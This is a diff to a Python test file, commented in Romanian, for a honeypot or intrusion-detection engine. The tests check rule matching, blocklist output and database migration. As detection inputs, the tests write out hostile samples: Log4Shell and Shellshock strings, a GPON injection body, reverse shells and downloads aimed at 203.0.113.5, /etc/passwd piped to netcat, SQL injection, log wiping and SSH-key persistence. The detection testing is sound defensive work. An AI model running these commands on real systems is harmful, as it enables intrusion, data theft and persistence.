@@ -11,18 +11,20 @@ from collections import Counter
 from datetime import datetime, timedelta, timezone
 
 from filters import (check_event, command_words, is_internal, build_alert, alert_view, describe,
-                     BruteForceTracker, HONEYTOKENS, COMMAND_PATTERNS, COMMAND_WORDS, HTTP_RULES)
+                     BruteForceTracker, HONEYTOKENS, COMMAND_PATTERNS, COMMAND_WORDS, HTTP_RULES,
+                     HEADER_RULES)
 from events import validate_event
 from engine import Engine
-from storage import SqliteStorage
+from storage import SqliteStorage, SCHEMA_VERSION
 import rebuild_db
+from reader import read_events
 from scoring import score_to_severity
 from sessions import group_sessions, session_summary, STAGES
 from recommendations import DEFAULT_RECOMMENDATION
 from profiles import attacker_profile
 from correlation import correlate, jaccard, gather_indicators, UnionFind
 from clustering import cluster, behavior_signature
-from blocklist import build_blocklist, dangerous_ips
+from blocklist import format_blocklist
 from attack_techniques import technique_for, navigator_layer
 from texts import RULE_LABELS, present_stages, present_campaign, present_family
 
@@ -34,9 +36,13 @@ def command(text, url=""):
             "payload_details": {"command": text, "extracted_url": url}}
 
 
-def http(path):
-    return {"event_type": "http_request", "source_ip": "1.2.3.4",
-            "payload_details": {"http_path": path}}
+def http(path, ua=None, body=None):
+    payload = {"http_path": path}
+    if ua is not None:
+        payload["http_user_agent"] = ua
+    if body is not None:
+        payload["raw_data"] = body
+    return {"event_type": "http_request", "source_ip": "1.2.3.4", "payload_details": payload}
 
 
 def login(user, password, success, second, ip="1.2.3.4", session="s1"):
@@ -171,10 +177,83 @@ def test_behavior_builds_the_profile_score():
     full_attack = [{"source_ip": "2.2.2.2", "severity": "CRITICAL", "score": 45, "protocol": "SSH"},
                    {"source_ip": "2.2.2.2", "severity": "HIGH", "score": 40, "protocol": "SSH"},
                    {"source_ip": "2.2.2.2", "severity": "CRITICAL", "score": 45, "protocol": "SSH"}]
-    p_scan = attacker_profile("1.1.1.1", [], scanner, 1)
-    p_full = attacker_profile("2.2.2.2", [], full_attack, 3)
+    p_scan = attacker_profile("1.1.1.1", [], scanner, {"count": 1, "score": 6, "max_score": 6, "rules": []})
+    p_full = attacker_profile("2.2.2.2", [], full_attack, {"count": 3, "score": 130, "max_score": 45, "rules": []})
     assert p_scan["threat_score"] == 6 and p_scan["overall_severity"] == "LOW"
     assert p_full["threat_score"] == 130 and p_full["overall_severity"] == "CRITICAL"
+
+
+def test_attacker_profile_counts_all_alerts():
+    # login reusit (CRITICAL), apoi 6 porturi scanate; dashboard-ul vede doar ultimele 5 alerte
+    engine = Engine(SqliteStorage(":memory:", None, None), cache_seconds=0, recent_alerts=5)
+    now = datetime(2026, 12, 5, 10, 0, tzinfo=timezone.utc)
+    ip = "45.155.205.233"
+    engine.ingest([full(ip=ip, when=now, credentials={"username": "root", "password": "root", "success": True})])
+    engine.ingest([full(event_type="port_scan", ip=ip, when=now + timedelta(seconds=n), protocol="TCP_RAW",
+                        target_port=1000 + n) for n in range(6)])
+    profile = engine.attacker(ip)
+    assert profile["total_alerts"] == 7
+    assert profile["worst_severity"] == "CRITICAL"          # inainte: LOW (doar din ultimele 5)
+    assert profile["threat_score"] == 45 + 6 * 2              # inainte: 5 * 2 = 10
+    assert profile["recommendations"][0].startswith("Schimba parolele implicite")
+    assert engine.blocklist() == [(ip, 57)]                   # acelasi scor ca in blocklist
+
+
+def test_timestamp_must_fit_in_utc():
+    # o data valida ca text, dar anul 0 / 10000 in UTC: salvarea ar crapa la fiecare retrimitere
+    for timestamp in ("0001-01-01T00:00:00+01:00", "9999-12-31T23:30:00-01:00"):
+        assert validate_event(full(timestamp=timestamp))[1] == "bad:timestamp"
+    engine = Engine(SqliteStorage(":memory:", None, None), cache_seconds=0)
+    result = engine.ingest([full(timestamp="0001-01-01T00:00:00+01:00"), full(ip="5.6.7.8")])
+    assert result["accepted"] == 1 and result["rejected"] == 1   # lotul trece, doar evenimentul stricat e pus deoparte
+    # anii mici raman in ordine in baza (strftime("%Y") pe Linux scrie "999", nu "0999")
+    engine.ingest([full(ip="9.9.9.9", timestamp="0999-01-01T00:00:00Z")])
+    assert ("0999-01-01T00:00:00.000Z",) in engine.storage.conn.execute("SELECT timestamp FROM events").fetchall()
+
+
+def test_brute_force_counting_is_fast_and_exact():
+    # acelasi numar ca numaratul vechi (toate greselile din +-10 minute), pe un sir in ordine
+    rng = random.Random(5)
+    tracker = BruteForceTracker()
+    start = datetime(2026, 12, 5, 10, 0, tzinfo=timezone.utc)
+    seen = []
+    when = start
+    for _ in range(3000):
+        when += timedelta(seconds=rng.choice([0, 0.2, 1, 5, 30, 200]))
+        seen.append(when)
+        expected = sum(1 for old in seen if abs(when - old) <= tracker.window)
+        assert tracker.add_failure("1.2.3.4", when) == expected
+    # un eveniment mai vechi (lot intarziat) nu mai sterge greselile noi ale IP-ului
+    tracker = BruteForceTracker()
+    for n in range(10):
+        tracker.add_failure("1.2.3.4", start + timedelta(seconds=n))
+    tracker.add_failure("1.2.3.4", start - timedelta(minutes=30))
+    assert tracker.add_failure("1.2.3.4", start + timedelta(seconds=11)) == 11
+    # 50 de parole/s de la un IP, 10 minute: inainte ~75 s de procesor, acum sub o secunda
+    tracker = BruteForceTracker()
+    began = datetime.now()
+    for n in range(30000):
+        tracker.add_failure("1.2.3.4", start + timedelta(seconds=n / 50))
+    assert (datetime.now() - began).total_seconds() < 5
+    assert len(tracker.failures["1.2.3.4"]) == 30000
+
+
+def test_obfuscated_log4shell():
+    for text in ("${${lower:j}ndi:ldap://203.0.113.5/a}", "${${::-j}${::-n}${::-d}${::-i}:ldap://x/a}",
+                 "${jn${lower:d}i:ldap://x/a}", "${j${upper:n}di:rmi://x/a}", "%24%7Bjndi:ldap://x/a%7D"):
+        assert check_event(http("/?x=" + text)).rule == "web_log4shell", text
+        assert check_event(http("/", ua=text)).rule == "web_log4shell", text
+
+
+def test_broken_request_line():
+    # o cerere pe care serverul n-a putut-o citi (spatii necodate): agentul pune linia in raw_data
+    event = {"event_type": "http_request", "source_ip": "1.2.3.4", "payload_details": {
+        "raw_data": "GET /cgi-bin/;cd /tmp;wget http://203.0.113.5/a.sh;sh a.sh HTTP/1.1"}}
+    assert check_event(event).rule == "web_command_injection"
+    assert reason(event) == ("incearca sa ruleze comenzi (wget) pe ruta: "
+                             "GET /cgi-bin/;cd /tmp;wget http://203.0.113.5/a.sh;sh a.sh HTTP/1.1")
+    # o cerere normala cu body ramane "in body"
+    assert "(wget in body)" in reason(http("/x", body="a=`wget http://x/a`"))
 
 
 def test_stats_count_everything():
@@ -207,10 +286,9 @@ def test_attack_technique_tagging():
     assert technique_for("login_success")[0] == "T1078"
     assert technique_for("download_attempt")[0] == "T1105"
     assert technique_for("ceva necunoscut") is None
-    # layer-ul pentru Navigator numara tehnicile
-    alerts = [{"technique": "T1078", "technique_name": "Valid Accounts"}] * 2
-    layer = navigator_layer(alerts)
-    assert layer["techniques"][0] == {"techniqueID": "T1078", "score": 2, "comment": "Valid Accounts"}
+    # layer-ul pentru Navigator numara tehnicile; doua reguli cu aceeasi tehnica se aduna
+    layer = navigator_layer({"login_success": 1, "honeytoken_login": 1, "regula necunoscuta": 5})
+    assert layer["techniques"] == [{"techniqueID": "T1078", "score": 2, "comment": "Valid Accounts"}]
 
 
 def test_clustering_groups_similar_behavior():
@@ -319,16 +397,120 @@ def test_honeytokens_match_the_agent():
     assert sorted(in_go) == sorted(in_python), f"fs.go are {in_go}, filters.py are {in_python}"
 
 
-def test_blocklist_filters_by_score():
-    alerts = [
-        {"source_ip": "1.1.1.1", "score": 45},   # grav -> intra
-        {"source_ip": "2.2.2.2", "score": 6},    # usor -> nu intra
-        {"source_ip": "1.1.1.1", "score": 40},   # acelasi IP, se aduna
-    ]
-    chosen = dangerous_ips(alerts, min_score=25)
-    assert chosen == [("1.1.1.1", 85)]
-    assert "1.1.1.1" in build_blocklist(alerts, "nftables")
-    assert "2.2.2.2" not in build_blocklist(alerts)
+def test_blocklist_uses_all_alerts():
+    # recent_alerts=2: dashboard-ul vede doar ultimele 2 alerte, dar blocklist-ul si harta ATT&CK
+    # se fac din TOATE (inainte, un IP periculos iesea din lista dupa 500 de alerte noi)
+    storage = SqliteStorage(":memory:", None, None)
+    engine = Engine(storage, cache_seconds=0, recent_alerts=2)
+    now = datetime(2026, 11, 17, 10, 0, tzinfo=timezone.utc)
+    bad, lab = "45.155.205.233", "192.168.1.50"
+    root = {"username": "root", "password": "root", "success": True}
+    engine.ingest([full(ip=bad, when=now, credentials=root),                                   # 45
+                   full(event_type="command_exec", ip=bad, when=now,
+                        payload_details={"command": "crontab -l"}),                           # 45
+                   full(ip=lab, when=now, credentials=root),                                   # 45, privat
+                   full(event_type="command_exec", ip="2.2.2.2", when=now,
+                        payload_details={"command": "uname -a"})])                            # 6: prea putin
+    engine.ingest([full(event_type="port_scan", ip=f"9.9.9.{n}", when=now, protocol="TCP_RAW")
+                   for n in range(3)])                                                         # 2 fiecare
+
+    assert all(a["source_ip"] != bad for a in engine.alerts()[1])   # iesit din ultimele alerte...
+    assert engine.blocklist() == [(bad, 90), (lab, 45)]             # ...dar ramane de blocat
+    assert format_blocklist(engine.blocklist()) == f"{bad}\n{lab}"
+    hidden = Engine(storage, include_internal=False, cache_seconds=0)
+    assert hidden.blocklist() == [(bad, 90)]                        # INCLUDE_INTERNAL=false: fara IP-ul privat
+
+    assert engine.rule_counts() == {"login_success": 2, "cron_persistence": 1, "system_discovery": 1,
+                                    "port_probe": 3}
+    layer = navigator_layer(engine.rule_counts())
+    assert [(t["techniqueID"], t["score"]) for t in layer["techniques"]] == [
+        ("T1046", 3), ("T1078", 2), ("T1053.003", 1), ("T1082", 1)]
+
+
+def test_nftables_handles_ipv6_and_empty():
+    text = format_blocklist([("1.1.1.1", 90), ("2001:db8::1", 50)], "nftables")
+    assert "type ipv4_addr\n    elements = { 1.1.1.1 }" in text      # un IPv6 intr-un set ipv4_addr
+    assert "type ipv6_addr\n    elements = { 2001:db8::1 }" in text   # strica tot fisierul in nft
+    assert "elements" not in format_blocklist([], "nftables")          # "elements = { }" e eroare in nft
+    assert format_blocklist([("1.1.1.1", 90)], "fail2ban") == "fail2ban-client set sshd banip 1.1.1.1"
+
+
+# --- toate regulile se verifica, ramane cea mai grava ---------------------
+
+def test_strongest_command_rule_wins():
+    # inainte castiga prima regula gasita, chiar daca era mai slaba
+    assert check_event(command("chmod +x /tmp/x; crontab /tmp/c")).rule == "cron_persistence"
+    assert check_event(command("cat /etc/passwd | nc 203.0.113.5 80")).rule == "netcat"
+    assert check_event(command("nohup nc 203.0.113.5 4444 &")).rule == "netcat"
+    shell = command("curl http://203.0.113.5/x.sh | bash -i >& /dev/tcp/203.0.113.5/4444 0>&1",
+                    "http://203.0.113.5/x.sh")
+    assert check_event(shell).rule == "reverse_shell" and severity(shell) == "CRITICAL"
+    # la egalitate ramane prima din tabel, ca inainte
+    assert check_event(command("wget http://x/bot", "http://x/bot")).rule == "download_attempt"
+    assert check_event(command("echo k >> ~/.ssh/authorized_keys; crontab -l")).rule == "ssh_key_persistence"
+
+
+def test_modern_command_variants():
+    assert check_event(command("python3 -c 'import socket,os,pty'")).rule == "python_exec"
+    assert check_event(command("echo cGF5bG9hZA== | base64 --decode | sh")).rule == "decode_payload"
+    assert check_event(command("bash -i >& /dev/udp/203.0.113.5/53 0>&1")).rule == "reverse_shell"
+    assert check_event(command("busybox nc 203.0.113.5 4444 -e /bin/sh")).rule == "reverse_shell"
+    assert check_event(command("unset HISTFILE")).rule == "clear_history"
+    assert check_event(command("cat /dev/null > /var/log/wtmp")).rule == "clear_logs"
+    assert check_event(command("chmod 777 /tmp/.x")).rule == "make_executable"
+    assert check_event(command("ncat 203.0.113.5 4444")).rule == "netcat"
+    # spatii in plus, tab-uri, comenzi pe mai multe randuri (here-document): cautate ca una
+    assert check_event(command("bash\t -i")).rule == "reverse_shell"
+    assert check_event(command("cat <<EOF >> /root/.ssh/authorized_keys\nssh-rsa AAAA\nEOF")).rule \
+        == "ssh_key_persistence"
+    assert score(command("ssh -i key root@203.0.113.5")) == 0    # "-i" nu e reverse shell
+
+
+# --- HTTP: adresa, User-Agent si body ----------------------------------------
+
+def test_http_checks_user_agent_and_body():
+    log4shell = http("/", ua="${jndi:ldap://203.0.113.5/a}")
+    assert check_event(log4shell).rule == "web_log4shell" and severity(log4shell) == "CRITICAL"
+    # acelasi tipar "... pe ruta: ..." ca inainte: dashboard-ul il traduce la fel
+    assert reason(log4shell) == "Log4Shell (${jndi: in User-Agent) pe ruta: /"
+    shellshock = http("/cgi-bin/status", ua="() { :; }; /bin/bash -c 'wget http://203.0.113.5/x'")
+    assert check_event(shellshock).rule == "web_shellshock" and severity(shellshock) == "CRITICAL"
+    alert = alert_view(build_alert(shellshock, check_event(shellshock)), shellshock)
+    assert alert["technique"] == "T1190" and alert["recommendation"] != DEFAULT_RECOMMENDATION
+    # User-Agent-ul unei unelte nu e o comanda injectata
+    assert score(http("/", ua="curl/8.5.0")) == 0 and score(http("/", ua="Wget/1.21.4")) == 0
+
+    # exploit IoT in body-ul unui POST (GPON): adresa singura nu spune nimic
+    gpon = http("/GponForm/diag_Form?images/",
+                body="XWebPageName=diag&diag_action=ping&dest_host=`busybox+wget+http://203.0.113.5/m+-O+->/tmp/m`")
+    assert check_event(gpon).rule == "web_command_injection"
+    assert reason(gpon) == "incearca sa ruleze comenzi (wget in body) pe ruta: /GponForm/diag_Form?images/"
+    # gasit si in adresa, si in body: ramane adresa, cu textul de pana acum
+    both = http("/cgi-bin/;wget%20http://x/a", body="wget http://x/a")
+    assert reason(both) == "incearca sa ruleze comenzi (wget) pe ruta: /cgi-bin/;wget%20http://x/a"
+    # o logare web: exploit-ul din body nu se pierde in spatele regulii de login
+    event = http_login("/login.cgi", "admin", "x")
+    event["payload_details"]["raw_data"] = "user=admin&cmd=reboot"
+    assert check_event(event, BruteForceTracker()).rule == "web_command_injection"
+
+
+def test_plus_is_a_space_in_urls():
+    assert check_event(http("/index.php?id=1+union+select+1,2")).rule == "web_sql_injection"
+    assert check_event(http("/?q=1'+or+'1'='1")).rule == "web_sql_injection"
+    assert check_event(http("/?id=1%20UNION%20%20ALL%20SELECT%201")).rule == "web_sql_injection"
+
+
+def test_reader_skips_bad_lines():
+    with tempfile.TemporaryDirectory() as folder:
+        path = os.path.join(folder, "events.jsonl")
+        with open(path, "w", encoding="utf-8") as f:
+            f.write('{"a": 1}\n\n# comentariu\n{stricat\n[1, 2]\n{"b": 2}\n')
+        assert read_events(path) == [{"a": 1}, {"b": 2}]
+        try:   # fisier lipsa: eroare, nu "0 evenimente" (main.py o afiseaza)
+            read_events(os.path.join(folder, "lipsa.jsonl"))
+            assert False, "trebuia sa arunce FileNotFoundError"
+        except FileNotFoundError:
+            pass
 
 
 # --- pregatit pentru baza de date: cele 8 probleme, intr-un singur test ----
@@ -412,7 +594,7 @@ def test_ready_for_the_database():
     assert engine.summaries()[0]["stages"][0] == "connect"
     assert present_stages({"stages": ["connect", "persistence"]})["stages"] == ["conectare", "persistenta"]
     assert present_family({"code": "web_scanner", "common_behavior": []})["label"] == "scanner web"
-    for table in (COMMAND_PATTERNS, COMMAND_WORDS, HTTP_RULES):
+    for table in (COMMAND_PATTERNS, COMMAND_WORDS, HTTP_RULES, HEADER_RULES):
         assert all(rule in RULE_LABELS for _, _, rule in table)
     trick = command("uname; echo brute-force fisier-momeala")      # textul atacatorului nu schimba tehnica
     assert alert_view(build_alert(trick, check_event(trick)), trick)["technique"] == "T1082"
@@ -551,6 +733,25 @@ def test_sqlite_storage():
             assert False, "trebuia sa refuze baza veche"
         except RuntimeError as error:
             assert "rebuild_db.py" in str(error)
+
+        # o baza v2 (alte indexuri, aceleasi date) se aduce la zi singura, fara rebuild_db.py
+        v2 = os.path.join(folder, "v2.db")
+        storage = SqliteStorage(v2, None, None)
+        Engine(storage).ingest(attack)
+        storage.conn.executescript("DROP INDEX alerts_by_rule; DROP INDEX alerts_by_ip;"
+                                   " CREATE INDEX alerts_by_ip ON alerts (source_ip, internal);"
+                                   " PRAGMA user_version = 2;")
+        storage.close()
+        storage = SqliteStorage(v2, None, None)
+        try:
+            assert storage.conn.execute("PRAGMA user_version").fetchone()[0] == SCHEMA_VERSION == 3
+            columns = [row[2] for row in storage.conn.execute("PRAGMA index_info(alerts_by_ip)")]
+            assert columns == ["source_ip", "internal", "score"]
+            assert storage.conn.execute("PRAGMA index_info(alerts_by_rule)").fetchall()
+            assert count(storage, "events") == 5 and count(storage, "alerts") == 2
+            assert Engine(storage, cache_seconds=0).blocklist() == [(attacker, 33)]   # 8 + brute force 25
+        finally:
+            storage.close()
 
 
 def random_events(seed, count):
@@ -720,9 +921,14 @@ if __name__ == "__main__":
         test_mirai_probes, test_persistence_and_cleanup, test_http_rules, test_internal_ip,
         test_successful_login, test_brute_force_scales_with_attempts, test_session_stages,
         test_every_rule_has_a_recommendation, test_behavior_builds_the_profile_score,
+        test_attacker_profile_counts_all_alerts, test_timestamp_must_fit_in_utc,
+        test_brute_force_counting_is_fast_and_exact, test_obfuscated_log4shell, test_broken_request_line,
         test_stats_count_everything, test_correlation_recovers_a_botnet,
         test_attack_technique_tagging, test_clustering_groups_similar_behavior,
-        test_blocklist_filters_by_score, test_http_login_also_checks_the_path,
+        test_blocklist_uses_all_alerts, test_nftables_handles_ipv6_and_empty,
+        test_strongest_command_rule_wins, test_modern_command_variants,
+        test_http_checks_user_agent_and_body, test_plus_is_a_space_in_urls, test_reader_skips_bad_lines,
+        test_http_login_also_checks_the_path,
         test_command_injection_in_url, test_honeytoken_file_read, test_honeytoken_login_beats_brute_force,
         test_honeytoken_alerts_are_tagged, test_correlation_links_honeytoken_reader_and_user,
         test_session_keeps_usernames, test_honeytokens_match_the_agent, test_ready_for_the_database,
